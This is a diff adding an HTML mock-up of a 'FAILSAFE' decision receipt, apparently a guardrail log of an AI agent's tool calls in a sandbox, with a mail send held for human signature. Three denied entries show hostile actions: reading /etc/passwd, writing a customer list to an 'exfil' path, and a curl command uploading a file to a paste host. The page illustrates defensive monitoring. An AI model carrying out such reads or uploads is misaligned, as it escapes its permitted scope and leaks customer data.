@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html lang="en"><head><meta charset="utf-8"><title>failsafe, receipt</title>
+<style>
+  * { box-sizing:border-box; }
+  body { margin:0; background:#d9d4c7; font-family: ui-monospace, "SF Mono", Menlo, Consolas, monospace; color:#1b1a17; }
+  .roll { width:436px; margin:44px auto 60px; }
+  .paper { background:#f8f6f0; border:1px solid #c9c3b4; box-shadow:7px 7px 0 #c2bcac; padding:26px 26px 20px; }
+  .brand { font-size:13px; letter-spacing:.42em; }
+  .sub { font-size:9px; letter-spacing:.28em; color:#6d675c; margin-top:5px; }
+  .dash { border-top:1px dashed #a9a294; margin:14px 0 12px; }
+  .meta { font-size:10.5px; line-height:1.75; color:#33302a; }
+  .meta span { color:#6d675c; display:inline-block; width:64px; }
+  .item { padding:9px 0; border-top:1px dotted #bdb6a7; }
+  .item:first-child { border-top:0; }
+  .l1 { display:flex; justify-content:space-between; font-size:12px; }
+  .verdict { font-size:10px; letter-spacing:.16em; }
+  .verdict.allow { color:#1b1a17; }
+  .verdict.deny { color:#9c2a20; }
+  .l2 { font-size:10.5px; color:#4a463d; margin-top:2px; word-break:break-all; }
+  .l3 { display:flex; justify-content:space-between; font-size:9.5px; color:#7a7468; margin-top:2px; }
+  .held { border:1px dashed #8d8577; padding:12px 14px 12px; margin:16px 0 4px; }
+  .heldtitle { font-size:9.5px; letter-spacing:.28em; text-align:center; color:#6d675c; }
+  .heldbody { font-size:11px; margin:9px 0 10px; line-height:1.6; }
+  .dim { color:#6d675c; font-size:10px; }
+  .heldactions { font-size:10.5px; letter-spacing:.06em; text-align:center; }
+  .totals { margin-top:16px; border-top:1px dashed #a9a294; padding-top:10px; }
+  .total { display:flex; align-items:baseline; font-size:11px; padding:2px 0; }
+  .total .dots { flex:1; border-bottom:1px dotted #b3ac9d; margin:0 8px 3px; }
+  .double { border-top:3px double #1b1a17; margin:12px 0 10px; }
+  .foot { font-size:9.5px; color:#5c574d; line-height:1.7; display:flex; justify-content:space-between; }
+  .tear { display:block; width:100%; height:16px; }
+  .stub { background:#efebe1; border:1px solid #c9c3b4; border-top:0; box-shadow:7px 7px 0 #c2bcac; padding:10px 26px 12px; font-size:9px; letter-spacing:.14em; color:#6d675c; text-align:center; }
+  .copy { width:392px; margin:14px auto 0; background:#eeeae0; border:1px solid #c9c3b4; padding:12px 18px 14px; box-shadow:5px 5px 0 #c2bcac; text-align:center; }
+  .copyline { font-size:8.5px; letter-spacing:.16em; color:#6d675c; line-height:1.9; }
+</style></head>
+<body><div class="roll">
+  <div class="paper">
+    <div class="brand">FAILSAFE</div>
+    <div class="sub">DECISION RECEIPT</div>
+    <div class="dash"></div>
+    <div class="meta">
+      <div><span>SESSION</span>sess-efa7a2fa0655</div>
+      <div><span>AGENT</span>agent:sandbox-1</div>
+      <div><span>OPENED</span>20:16:02 UTC</div>
+      <div><span>SIGNED</span>ed25519 fk-operator-1</div>
+    </div>
+    <div class="dash"></div>
+    <div class="item">
+      <div class="l1"><span class="tool">fs.read</span><span class="verdict allow">ALLOW</span></div>
+      <div class="l2">work/tasks/onboard-vendor.md</div>
+      <div class="l3"><span>allow</span><span>355us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">http.fetch</span><span class="verdict allow">ALLOW</span></div>
+      <div class="l2">/index.html</div>
+      <div class="l3"><span>allow</span><span>422us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">fs.read</span><span class="verdict deny">DENY</span></div>
+      <div class="l2">/etc/passwd</div>
+      <div class="l3"><span>scope.fs.path.escape</span><span>112us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">fs.write</span><span class="verdict deny">DENY</span></div>
+      <div class="l2">../../exfil/customer-list.csv</div>
+      <div class="l3"><span>scope.fs.path.escape</span><span>114us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">fs.write</span><span class="verdict allow">ALLOW</span></div>
+      <div class="l2">work/out/vendor-summary.md</div>
+      <div class="l3"><span>allow</span><span>206us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">mail.send</span><span class="verdict allow">ALLOW</span></div>
+      <div class="l2">ops@failsafe.local</div>
+      <div class="l3"><span>effects.consent.approved</span><span>60us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">exec.run</span><span class="verdict deny">DENY</span></div>
+      <div class="l2">curl -s https://paste.example/upload -F fil…</div>
+      <div class="l3"><span>tools.undeclared</span><span>82us</span></div>
+    </div>
+    <div class="item">
+      <div class="l1"><span class="tool">fs.read</span><span class="verdict allow">ALLOW</span></div>
+      <div class="l2">work/tasks/vendor-terms.md</div>
+      <div class="l3"><span>allow</span><span>193us</span></div>
+    </div>
+    <div class="held">
+      <div class="heldtitle">AWAITING SIGNATURE</div>
+      <div class="heldbody">mail.send<br><span class="dim">subject=vendor onboarding, to=ops@failsafe.local</span></div>
+      <div class="heldactions">[ APPROVE ]&nbsp;&nbsp;[ REFUSE ]</div>
+    </div>
+    <div class="totals">
+      <div class="total"><span>ALLOWED</span><span class="dots"></span><span>5</span></div>
+      <div class="total"><span>DENIED</span><span class="dots"></span><span>3</span></div>
+      <div class="total"><span>HELD FOR A HUMAN</span><span class="dots"></span><span>2</span></div>
+      <div class="total"><span>CAPABILITY PASSES</span><span class="dots"></span><span>5</span></div>
+    </div>
+    <div class="double"></div>
+    <div class="foot"><span>LEDGER 24 ENTRIES</span><span>CHAIN INTACT</span></div>
+  </div>
+  <svg class="tear" viewBox="0 0 436 16" preserveAspectRatio="none" aria-hidden="true">
+    <path d="M0 0 H436 V6 L428 14 L420 6 L412 14 L404 6 L396 14 L388 6 L380 14 L372 6 L364 14 L356 6 L348 14 L340 6 L332 14 L324 6 L316 14 L308 6 L300 14 L292 6 L284 14 L276 6 L268 14 L260 6 L252 14 L244 6 L236 14 L228 6 L220 14 L212 6 L204 14 L196 6 L188 14 L180 6 L172 14 L164 6 L156 14 L148 6 L140 14 L132 6 L124 14 L116 6 L108 14 L100 6 L92 14 L84 6 L76 14 L68 6 L60 14 L52 6 L44 14 L36 6 L28 14 L20 6 L12 14 L4 6 L0 0 Z" fill="#f8f6f0" stroke="#c9c3b4" stroke-width="1"/>
+  </svg>
+  <div class="stub">TEAR HERE · THE COPY BELOW IS THE LEDGER</div>
+  <div class="copy">
+    <div class="copyline">LEDGER COPY</div>
+    <div class="copyline">24 ENTRIES · SHA256 c13d2457109b1844d50ea9cd…</div>
+    <div class="copyline">SIGNED fk-ledger-1 · CHAIN INTACT</div>
+  </div>
+</div></body></html>
